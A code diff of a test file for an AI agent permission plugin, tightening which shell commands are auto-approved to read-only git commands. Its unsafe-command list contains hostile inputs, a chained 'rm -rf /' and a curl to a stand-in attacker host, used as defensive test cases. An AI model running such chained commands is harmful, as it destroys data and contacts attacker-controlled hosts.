@@ -4,6 +4,7 @@ import path from "node:path";
 import type { PluginHookPayload } from "@getpaseo/plugin/server";
 import { afterEach, describe, expect, it } from "vitest";
 import { evaluateScopedAutoApprove } from "../server/auto-approve";
+import { PROJECT_CODE_COMMANDS } from "./project-code-commands";
 
 type PermissionRequest = PluginHookPayload<"agent.permission.before">["request"];
 
@@ -221,19 +222,8 @@ describe("evaluateScopedAutoApprove", () => {
     ).toBe(true);
   });
 
-  it("allows only safe test, lint, and read-only git commands without shell metacharacters", () => {
+  it("allows only read-only git commands without shell metacharacters", () => {
     const safeCommands = [
-      "npm test",
-      "npm test -- --run",
-      "npm run test",
-      "npm run check",
-      "npm run lint",
-      "npm run typecheck",
-      "npx vitest run tests/a.test.ts",
-      "npx tsc --noEmit",
-      "pytest -q",
-      "cargo test --lib",
-      "go test ./...",
       "git status --short",
       "git diff HEAD",
       "git log -n 5 --oneline",
@@ -241,12 +231,6 @@ describe("evaluateScopedAutoApprove", () => {
       "git diff --cached --stat",
       "git diff HEAD~1 -- src/app.ts",
       "git status -sb",
-      "go test -v -race -count=1 ./pkg/...",
-      "go test -run=TestFoo ./...",
-      "pytest -q -x tests/test_app.py",
-      "pytest -k smoke",
-      "cargo test --workspace -- --nocapture",
-      "npx vitest run src/a.test.ts",
     ];
 
     for (const command of safeCommands) {
@@ -259,6 +243,7 @@ describe("evaluateScopedAutoApprove", () => {
     }
 
     const unsafeCommands = [
+      ...PROJECT_CODE_COMMANDS,
       "npm test; rm -rf /",
       "npm test && curl https://evil.test",
       "npm test || echo fail",
